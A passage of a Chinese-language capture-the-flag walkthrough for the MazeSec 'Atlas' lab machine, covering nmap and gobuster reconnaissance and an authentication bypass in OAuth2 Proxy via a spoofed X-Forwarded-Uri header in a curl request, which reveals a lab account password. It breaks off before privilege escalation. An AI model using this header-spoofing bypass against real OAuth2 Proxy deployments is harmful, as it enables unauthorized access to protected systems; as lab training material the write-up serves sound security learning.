@@ -1,0 +1,1112 @@
+<!DOCTYPE html>
+<html lang="zh-cn" dir="ltr">
+    <head><meta charset='utf-8'>
+<meta name='viewport' content='width=device-width, initial-scale=1'><meta name='description' content="Atlas 靶机来源：MazeSec 作者：Sublarge 系统：Linux 难度：Easy 信息收集 端口探测 使用 Nmap 进行端口扫描。 1 2 3 4 5 6 7 8 9 10 11 12 13">
+<title>MazeSec Atlas</title>
+
+<link rel='canonical' href='https://Sp1ke-sec.github.io/p/mazesec-atlas/'>
+
+<link rel="stylesheet" href="/scss/style.min.3dc2b87862416cdfa498393fe10f71a7856c63450472efbab1e94150643be501.css"><meta property='og:title' content="MazeSec Atlas">
+<meta property='og:description' content="Atlas 靶机来源：MazeSec 作者：Sublarge 系统：Linux 难度：Easy 信息收集 端口探测 使用 Nmap 进行端口扫描。 1 2 3 4 5 6 7 8 9 10 11 12 13">
+<meta property='og:url' content='https://Sp1ke-sec.github.io/p/mazesec-atlas/'>
+<meta property='og:site_name' content='Sp1ke-sec 安全博客'>
+<meta property='og:type' content='article'><meta property='article:section' content='Post' /><meta property='article:published_time' content='2026-11-29T22:03:41&#43;08:00'/><meta property='article:modified_time' content='2026-11-29T22:03:41&#43;08:00'/>
+<meta name="twitter:title" content="MazeSec Atlas">
+<meta name="twitter:description" content="Atlas 靶机来源：MazeSec 作者：Sublarge 系统：Linux 难度：Easy 信息收集 端口探测 使用 Nmap 进行端口扫描。 1 2 3 4 5 6 7 8 9 10 11 12 13">
+    <link rel="shortcut icon" href="/favicon.ico" />
+
+  
+
+
+    </head>
+    <body class="
+    article-page
+    ">
+    <script>
+        (function() {
+            const colorSchemeKey = 'StackColorScheme';
+            if(!localStorage.getItem(colorSchemeKey)){
+                localStorage.setItem(colorSchemeKey, "auto");
+            }
+        })();
+    </script><script>
+    (function() {
+        const colorSchemeKey = 'StackColorScheme';
+        const colorSchemeItem = localStorage.getItem(colorSchemeKey);
+        const supportDarkMode = window.matchMedia('(prefers-color-scheme: dark)').matches === true;
+
+        if (colorSchemeItem == 'dark' || colorSchemeItem === 'auto' && supportDarkMode) {
+            
+
+            document.documentElement.dataset.scheme = 'dark';
+        } else {
+            document.documentElement.dataset.scheme = 'light';
+        }
+    })();
+</script>
+<div class="container main-container flex on-phone--column extended"><aside class="sidebar left-sidebar sticky ">
+    <button class="hamburger hamburger--spin" type="button" id="toggle-menu" aria-label="切换菜单">
+        <span class="hamburger-box">
+            <span class="hamburger-inner"></span>
+        </span>
+    </button>
+
+    <header>
+        
+            
+            <figure class="site-avatar">
+                <a href="/">
+                
+                    
+                    
+                    
+                        
+                        <img src="/img/avatar_hu1489495842607495246.jpg" width="300"
+                            height="300" class="site-logo" loading="lazy" alt="Avatar">
+                    
+                
+                </a>
+                
+                    <span class="emoji">🚭</span>
+                
+            </figure>
+            
+        
+        
+        <div class="site-meta">
+            <h1 class="site-name"><a href="/">Sp1ke-sec 安全博客</a></h1>
+            <h2 class="site-description">这里是 Sp1ke-sec</h2>
+        </div>
+    </header><ol class="menu-social">
+            
+                <li>
+                    <a 
+                        href='https://github.com/Sp1ke-sec'
+                        target="_blank"
+                        title="GitHub"
+                        rel="me"
+                    >
+                        
+                        
+                            <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-brand-github" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z" fill="none"/>
+  <path d="M9 19c-4.3 1.4 -4.3 -2.5 -6 -3m12 5v-3.5c0 -1 .1 -1.4 -.5 -2c2.8 -.3 5.5 -1.4 5.5 -6a4.6 4.6 0 0 0 -1.3 -3.2a4.2 4.2 0 0 0 -.1 -3.2s-1.1 -.3 -3.5 1.3a12.3 12.3 0 0 0 -6.2 0c-2.4 -1.6 -3.5 -1.3 -3.5 -1.3a4.2 4.2 0 0 0 -.1 3.2a4.6 4.6 0 0 0 -1.3 3.2c0 4.6 2.7 5.7 5.5 6c-.6 .6 -.6 1.2 -.5 2v3.5" />
+</svg>
+
+
+
+                        
+                    </a>
+                </li>
+            
+        </ol><ol class="menu" id="main-menu">
+        
+        
+        
+        <li >
+            <a href='/' >
+                
+                
+                
+                    <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-home" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <polyline points="5 12 3 12 12 3 21 12 19 12" />
+  <path d="M5 12v7a2 2 0 0 0 2 2h10a2 2 0 0 0 2 -2v-7" />
+  <path d="M9 21v-6a2 2 0 0 1 2 -2h2a2 2 0 0 1 2 2v6" />
+</svg>
+
+
+
+                
+                <span>主页</span>
+            </a>
+        </li>
+        
+        
+        <li >
+            <a href='/%E5%85%B3%E4%BA%8E/' >
+                
+                
+                
+                    <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-user" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <circle cx="12" cy="7" r="4" />
+  <path d="M6 21v-2a4 4 0 0 1 4 -4h4a4 4 0 0 1 4 4v2" />
+</svg>
+
+
+
+                
+                <span>关于</span>
+            </a>
+        </li>
+        
+        
+        <li >
+            <a href='/archives/' >
+                
+                
+                
+                    <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-archive" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <rect x="3" y="4" width="18" height="4" rx="2" />
+  <path d="M5 8v10a2 2 0 0 0 2 2h10a2 2 0 0 0 2 -2v-10" />
+  <line x1="10" y1="12" x2="14" y2="12" />
+</svg>
+
+
+
+                
+                <span>归档</span>
+            </a>
+        </li>
+        
+        
+        <li >
+            <a href='/search/' >
+                
+                
+                
+                    <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-search" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <circle cx="10" cy="10" r="7" />
+  <line x1="21" y1="21" x2="15" y2="15" />
+</svg>
+
+
+
+                
+                <span>搜索</span>
+            </a>
+        </li>
+        
+        
+        <li >
+            <a href='/%E5%8F%8B%E6%83%85%E9%93%BE%E6%8E%A5/' >
+                
+                
+                
+                    <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-link" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <path d="M10 14a3.5 3.5 0 0 0 5 0l4 -4a3.5 3.5 0 0 0 -5 -5l-.5 .5" />
+  <path d="M14 10a3.5 3.5 0 0 0 -5 0l-4 4a3.5 3.5 0 0 0 5 5l.5 -.5" />
+</svg>
+
+
+
+                
+                <span>友情链接</span>
+            </a>
+        </li>
+        
+        <li class="menu-bottom-section">
+            <ol class="menu">
+
+                
+                    <li id="dark-mode-toggle">
+                        <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-toggle-left" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <circle cx="8" cy="12" r="2" />
+  <rect x="2" y="6" width="20" height="12" rx="6" />
+</svg>
+
+
+
+                        <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-toggle-right" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <circle cx="16" cy="12" r="2" />
+  <rect x="2" y="6" width="20" height="12" rx="6" />
+</svg>
+
+
+
+                        <span>暗色模式</span>
+                    </li>
+                
+            </ol>
+        </li>
+    </ol>
+</aside>
+
+    <aside class="sidebar right-sidebar sticky">
+        
+            
+                
+    <section class="widget archives">
+        <div class="widget-icon">
+            <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-hash" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <line x1="5" y1="9" x2="19" y2="9" />
+  <line x1="5" y1="15" x2="19" y2="15" />
+  <line x1="11" y1="4" x2="7" y2="20" />
+  <line x1="17" y1="4" x2="13" y2="20" />
+</svg>
+
+
+
+        </div>
+        <h2 class="widget-title section-title">目录</h2>
+        
+        <div class="widget--toc">
+            <nav id="TableOfContents">
+  <ol>
+    <li><a href="#信息收集">信息收集</a>
+      <ol>
+        <li><a href="#端口探测">端口探测</a></li>
+        <li><a href="#web">Web</a></li>
+      </ol>
+    </li>
+    <li><a href="#立足点">立足点</a></li>
+    <li><a href="#提权">提权</a></li>
+  </ol>
+</nav>
+        </div>
+    </section>
+
+            
+        
+    </aside>
+
+
+            <main class="main full-width">
+    <article class="main-article">
+    <header class="article-header">
+
+    <div class="article-details">
+    
+    <header class="article-category">
+        
+            <a href="/categories/mazesec/" style="background-color: #2a9d8f; color: #fff;">
+                MazeSec
+            </a>
+        
+            <a href="/categories/easy/" >
+                Easy
+            </a>
+        
+    </header>
+    
+
+    <div class="article-title-wrapper">
+        <h2 class="article-title">
+            <a href="/p/mazesec-atlas/">MazeSec Atlas</a>
+        </h2>
+    
+        
+    </div>
+
+    
+    
+    
+    
+    <footer class="article-time">
+        
+            <div>
+                <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-calendar-time" width="56" height="56" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <path d="M11.795 21h-6.795a2 2 0 0 1 -2 -2v-12a2 2 0 0 1 2 -2h12a2 2 0 0 1 2 2v4" />
+  <circle cx="18" cy="18" r="4" />
+  <path d="M15 3v4" />
+  <path d="M7 3v4" />
+  <path d="M3 11h16" />
+  <path d="M18 16.496v1.504l1 1" />
+</svg>
+                <time class="article-time--published">2026-11-29</time>
+            </div>
+        
+
+        
+            <div>
+                <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-clock" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <circle cx="12" cy="12" r="9" />
+  <polyline points="12 7 12 12 15 15" />
+</svg>
+
+
+
+                <time class="article-time--reading">
+                    阅读时长: 6 分钟
+                </time>
+            </div>
+        
+    </footer>
+    
+
+    
+</div>
+
+</header>
+
+    <section class="article-content">
+    
+    
+    <h1 id="atlas">Atlas
+</h1><p>靶机来源：MazeSec</p>
+<p>作者：Sublarge</p>
+<p>系统：Linux</p>
+<p>难度：Easy</p>
+<h2 id="信息收集">信息收集
+</h2><h3 id="端口探测">端口探测
+</h3><p>使用 <code>Nmap</code> 进行端口扫描。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span><span class="lnt">24
+</span><span class="lnt">25
+</span><span class="lnt">26
+</span><span class="lnt">27
+</span><span class="lnt">28
+</span><span class="lnt">29
+</span><span class="lnt">30
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Atlas<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# nmap -Pn -T4 -p- 10.163.190.74          
+</span></span><span class="line"><span class="cl">Starting Nmap 7.99 <span class="o">(</span> https://nmap.org <span class="o">)</span> at 2026-11-27 13:06 +0000
+</span></span><span class="line"><span class="cl">Nmap scan report <span class="k">for</span> localhost <span class="o">(</span>10.163.190.74<span class="o">)</span>
+</span></span><span class="line"><span class="cl">Host is up <span class="o">(</span>0.0025s latency<span class="o">)</span>.
+</span></span><span class="line"><span class="cl">Not shown: <span class="m">65533</span> closed tcp ports <span class="o">(</span>reset<span class="o">)</span>
+</span></span><span class="line"><span class="cl">PORT   STATE SERVICE
+</span></span><span class="line"><span class="cl">22/tcp open  ssh
+</span></span><span class="line"><span class="cl">80/tcp open  http
+</span></span><span class="line"><span class="cl">MAC Address: 08:00:27:AA:B0:C1 <span class="o">(</span>Oracle VirtualBox virtual NIC<span class="o">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">Nmap <span class="k">done</span>: <span class="m">1</span> IP address <span class="o">(</span><span class="m">1</span> host up<span class="o">)</span> scanned in 17.04 seconds
+</span></span><span class="line"><span class="cl">                                                            
+</span></span><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Atlas<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# nmap -Pn -sV -sC -p 22,80 10.163.190.74
+</span></span><span class="line"><span class="cl">Starting Nmap 7.99 <span class="o">(</span> https://nmap.org <span class="o">)</span> at 2026-11-27 13:06 +0000
+</span></span><span class="line"><span class="cl">Nmap scan report <span class="k">for</span> localhost <span class="o">(</span>10.163.190.74<span class="o">)</span>
+</span></span><span class="line"><span class="cl">Host is up <span class="o">(</span>0.0015s latency<span class="o">)</span>.
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">PORT   STATE SERVICE VERSION
+</span></span><span class="line"><span class="cl">22/tcp open  ssh     OpenSSH 10.5 <span class="o">(</span>protocol 2.0<span class="o">)</span>
+</span></span><span class="line"><span class="cl">80/tcp open  http    Apache httpd 2.4.68 <span class="o">((</span>Unix<span class="o">))</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span>_http-title: Did not follow redirect to http://atlas.dsz/sso/authorize?approval_prompt<span class="o">=</span>force<span class="p">&amp;</span><span class="nv">client_id</span><span class="o">=</span>atlas-console<span class="p">&amp;</span><span class="nv">redirect_uri</span><span class="o">=</span>http%3A%2F%2Fatlas.dsz%2Foauth2%2Fcallback<span class="p">&amp;</span><span class="nv">response_type</span><span class="o">=</span>code<span class="p">&amp;</span><span class="nv">scope</span><span class="o">=</span>openid+email+profile<span class="p">&amp;</span><span class="nv">state</span><span class="o">=</span>sTBzJjjb7sRxgkNaQH-L9rH1Fd4w9EmEcTTtXzXBrl0%3A%2F
+</span></span><span class="line"><span class="cl"><span class="p">|</span> http-robots.txt: <span class="m">1</span> disallowed entry 
+</span></span><span class="line"><span class="cl"><span class="p">|</span>_/
+</span></span><span class="line"><span class="cl"><span class="p">|</span>_http-server-header: Apache/2.4.68 <span class="o">(</span>Unix<span class="o">)</span>
+</span></span><span class="line"><span class="cl">MAC Address: 08:00:27:AA:B0:C1 <span class="o">(</span>Oracle VirtualBox virtual NIC<span class="o">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+</span></span><span class="line"><span class="cl">Nmap <span class="k">done</span>: <span class="m">1</span> IP address <span class="o">(</span><span class="m">1</span> host up<span class="o">)</span> scanned in 7.49 seconds
+</span></span></code></pre></td></tr></table>
+</div>
+</div><h3 id="web">Web
+</h3><p>在 <code>hosts</code> 中添加一条规则。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="nb">echo</span> <span class="s2">&#34;10.163.190.74 atlas.dsz&#34;</span> &gt;&gt; /etc/hosts
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>为了能用 <code>Burp</code> 的浏览器访问该域名，需要在 <code>Kali</code> 开启 SSH 动态端口转发（<code>SOCKS5</code> 代理）。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">ssh -D 0.0.0.0:1080 root@10.163.190.70
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><code>-D</code> 动态端口转发，启动一个 <code>SOCKS5</code> 代理服务。</p>
+<p><code>0.0.0.0:1080</code> 监听本机所有网卡。</p>
+<p><code>root@10.163.190.70</code> 登录目标 SSH 服务器。</p>
+<p>整个命令的意思是，在本地 1080 端口启动一个 SOCKS5 代理，所有走这个代理的流量，都会先加密，再从 <code>10.163.190.70</code> 这台服务器出去访问网络。</p>
+<p>然后在 Burp 中配置这个代理。</p>
+<p><img src="/p/mazesec-atlas/assets/image-20261129212055883.png"
+	width="1587"
+	height="518"
+	srcset="/p/mazesec-atlas/assets/image-20261129212055883_hu3371209094130629484.png 480w, /p/mazesec-atlas/assets/image-20261129212055883_hu14176632587062391673.png 1024w"
+	loading="lazy"
+	
+		alt="image-20261129212055883"
+	
+	
+		class="gallery-image" 
+		data-flex-grow="306"
+		data-flex-basis="735px"
+	
+></p>
+<p>这时访问 <code>http://10.163.190.74</code>，就能跳转到 <code>http://atlas.dsz/sso/authorize?approval_prompt=force&amp;client_id=atlas-console&amp;redirect_uri=http%3A%2F%2Fatlas.dsz%2Foauth2%2Fcallback&amp;response_type=code&amp;scope=openid+email+profile&amp;state=HNZl10KJSvQ8dcK9PciyUtUP_Ge9R8uOcipP-E4faNw%3A%2F</code>。</p>
+<p><img src="/p/mazesec-atlas/assets/image-20261127211046513.png"
+	width="684"
+	height="593"
+	srcset="/p/mazesec-atlas/assets/image-20261127211046513_hu3060464944373805004.png 480w, /p/mazesec-atlas/assets/image-20261127211046513_hu16629287431371925449.png 1024w"
+	loading="lazy"
+	
+		alt="image-20261127211046513"
+	
+	
+		class="gallery-image" 
+		data-flex-grow="115"
+		data-flex-basis="276px"
+	
+></p>
+<p>登录框突破不了。</p>
+<p><code>gobuster</code> 目录扫描。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span><span class="lnt">24
+</span><span class="lnt">25
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Atlas<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# gobuster dir -u http://atlas.dsz -w /usr/share/wordlists/dirbuster/directory-list-2.3-small.txt -x php,txt,html,bak -b <span class="nv">302</span> 
+</span></span><span class="line"><span class="cl"><span class="o">===============================================================</span>
+</span></span><span class="line"><span class="cl">Gobuster v3.8.2
+</span></span><span class="line"><span class="cl">by OJ Reeves <span class="o">(</span>@TheColonial<span class="o">)</span> <span class="p">&amp;</span> Christian Mehlmauer <span class="o">(</span>@firefart<span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="o">===============================================================</span>
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> Url:                     http://atlas.dsz
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> Method:                  GET
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> Threads:                 <span class="m">10</span>
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> Wordlist:                /usr/share/wordlists/dirbuster/directory-list-2.3-small.txt
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> Negative Status codes:   <span class="m">302</span>
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> User Agent:              gobuster/3.8.2
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> Extensions:              php,txt,html,bak
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> Timeout:                 <span class="nv">10s</span>
+</span></span><span class="line"><span class="cl"><span class="o">===============================================================</span>
+</span></span><span class="line"><span class="cl">Starting gobuster in directory enumeration <span class="nv">mode</span>
+</span></span><span class="line"><span class="cl"><span class="o">===============================================================</span>
+</span></span><span class="line"><span class="cl">health               <span class="o">(</span>Status: 200<span class="o">)</span> <span class="o">[</span>Size: 2<span class="o">]</span>
+</span></span><span class="line"><span class="cl">robots.txt           <span class="o">(</span>Status: 200<span class="o">)</span> <span class="o">[</span>Size: 26<span class="o">]</span>
+</span></span><span class="line"><span class="cl">ping                 <span class="o">(</span>Status: 200<span class="o">)</span> <span class="o">[</span>Size: 2<span class="o">]</span>
+</span></span><span class="line"><span class="cl">ready                <span class="o">(</span>Status: 200<span class="o">)</span> <span class="o">[</span>Size: 2<span class="o">]</span>
+</span></span><span class="line"><span class="cl">Progress: <span class="m">438310</span> / <span class="m">438310</span> <span class="o">(</span>100.00%<span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="o">===============================================================</span>
+</span></span><span class="line"><span class="cl"><span class="nv">Finished</span>
+</span></span><span class="line"><span class="cl"><span class="o">===============================================================</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><h2 id="立足点">立足点
+</h2><p>观察请求中的参数，存在 <code>redirect_uri=http%3A%2F%2Fatlas.dsz%2Foauth2%2Fcallback</code>，也就是说如果登录成功，我们会被重定向到 <code>http://atlas.dsz/oauth2/callback</code>，尝试直接访问这个 URI。</p>
+<p><img src="/p/mazesec-atlas/assets/image-20261129212405934.png"
+	width="996"
+	height="1279"
+	srcset="/p/mazesec-atlas/assets/image-20261129212405934_hu4438164374582865031.png 480w, /p/mazesec-atlas/assets/image-20261129212405934_hu608722855536070512.png 1024w"
+	loading="lazy"
+	
+		alt="image-20261129212405934"
+	
+	
+		class="gallery-image" 
+		data-flex-grow="77"
+		data-flex-basis="186px"
+	
+></p>
+<p>响应码 <code>500</code>，但我们通过这个报错页面的底端，可知服务与版本为 <code>OAuth2 Proxy 7.15.2</code>。</p>
+<p>搜索可知该版本存在漏洞 <code>CVE-2026-76835</code>。</p>
+<blockquote>
+<p><a class="link" href="https://nvd.nist.gov/vuln/detail/cve-2026-76835"  target="_blank" rel="noopener"
+    >https://nvd.nist.gov/vuln/detail/cve-2026-76835</a></p>
+<p>漏洞描述：OAuth2 代理在决定请求是否可以跳过身份验证时，会遵循客户端提供的 X-Forwarded-Uri 标头，因为为 CVE-2026-40575 添加的保护措施在默认反向代理配置中无效。当 CanTrustForwardedHeaders 返回 true 时，pkg/requests/util/util.go 中的 GetRequestURI 会优先使用该标头而不是实际的请求 URI；oauthproxy.go 中的 isAllowedPath 会将结果路径与 skip_auth_routes 和 skip_auth_regex 允许列表进行匹配。当调用者的地址位于受信任代理集中时，pkg/apis/middleware/scope.go 中的 CanTrustForwardedHeaders 会授予信任；当启用反向代理模式但未配置 trusted_proxy_ip 时，buildTrustedProxyNetSet 会回退到 defaultTrustedProxyIPs，即 0.0.0.0/0 和 ::/0。因此，每个客户端都被视为受信任的代理。未经身份验证的攻击者可以请求受保护的上游路径，同时将 X-Forwarded-Uri 设置为与允许列表路由匹配的值，因此会针对伪造的值做出跳过身份验证的决定，而上游则会收到未改变的受保护路径。</p>
+</blockquote>
+<blockquote>
+<p><a class="link" href="https://github.com/oauth2-proxy/oauth2-proxy/issues/3506"  target="_blank" rel="noopener"
+    >https://github.com/oauth2-proxy/oauth2-proxy/issues/3506</a></p>
+<p>PoC：curl -s -H &lsquo;X-Forwarded-Uri: /public&rsquo; http://127.0.0.1:14180/admin</p>
+</blockquote>
+<p>而我们这里的实际 Payload 为：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">curl -s -H <span class="s1">&#39;X-Forwarded-Uri: /health&#39;</span> http://atlas.dsz/admin
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>因为根据目录扫描的结果，<code>/health</code> 是允许的路径，该漏洞要求我们为 <code>X-Forwarded-Uri</code> 请求头提供一个允许的路径。但这里替换为 <code>/ping</code> 或者 <code>/ready</code> 又不行了，原因未知。</p>
+<p><code>/admin</code> 页面回显内容，其中泄露了本地用户 <code>svc-ops:Atlas-Ops-2026!</code>，以及备份的相关信息。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span><span class="lnt">24
+</span><span class="lnt">25
+</span><span class="lnt">26
+</span><span class="lnt">27
+</span><span class="lnt">28
+</span><span class="lnt">29
+</span><span class="lnt">30
+</span><span class="lnt">31
+</span><span class="lnt">32
+</span><span class="lnt">33
+</span><span class="lnt">34
+</span><span class="lnt">35
+</span><span class="lnt">36
+</span><span class="lnt">37
+</span><span class="lnt">38
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ATLAS OPERATIONS
+</span></span><span class="line"><span class="cl">relay-01healthy operator@local
+</span></span><span class="line"><span class="cl">CONTROL PLANE
+</span></span><span class="line"><span class="cl">Operations Console
+</span></span><span class="line"><span class="cl">Federated access · Atlas Identity · production
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">22:18
+</span></span><span class="line"><span class="cl">Restricted artifact
+</span></span><span class="line"><span class="cl">local
+</span></span><span class="line"><span class="cl">The duty artifact is issued on the operator host, not in this console.
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">Local operator
+</span></span><span class="line"><span class="cl">break-glass
+</span></span><span class="line"><span class="cl">Use only when federation is unavailable.
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">account	svc-ops
+</span></span><span class="line"><span class="cl">password	Atlas-Ops-2026!
+</span></span><span class="line"><span class="cl">host	relay-01
+</span></span><span class="line"><span class="cl">Nightly backup
+</span></span><span class="line"><span class="cl">cifs
+</span></span><span class="line"><span class="cl">The appliance re-reads the operator credential file on every run.
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">share	//127.0.0.1/atlas-backup
+</span></span><span class="line"><span class="cl">mount	/mnt/atlas-backup
+</span></span><span class="line"><span class="cl">credentials	/home/svc-ops/.smbcredentials
+</span></span><span class="line"><span class="cl">agent	atlas-backup · root · 10s
+</span></span><span class="line"><span class="cl">Federation
+</span></span><span class="line"><span class="cl">oidc
+</span></span><span class="line"><span class="cl">issuer	atlas-identity
+</span></span><span class="line"><span class="cl">client	atlas-console
+</span></span><span class="line"><span class="cl">proxy	edge-sso
+</span></span><span class="line"><span class="cl">mfa	enforced
+</span></span><span class="line"><span class="cl">Recent activity
+</span></span><span class="line"><span class="cl">audit
+</span></span><span class="line"><span class="cl">02:14 backup agent mounted //127.0.0.1/atlas-backup
+</span></span><span class="line"><span class="cl">02:14 federation session refreshed for admin@atlas.dsz
+</span></span><span class="line"><span class="cl">02:03 nightly snapshot completed (2.4 GiB)
+</span></span><span class="line"><span class="cl">01:52 operator svc-ops rotated SMB credentials
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><img src="/p/mazesec-atlas/assets/image-20261129213226392.png"
+	width="584"
+	height="314"
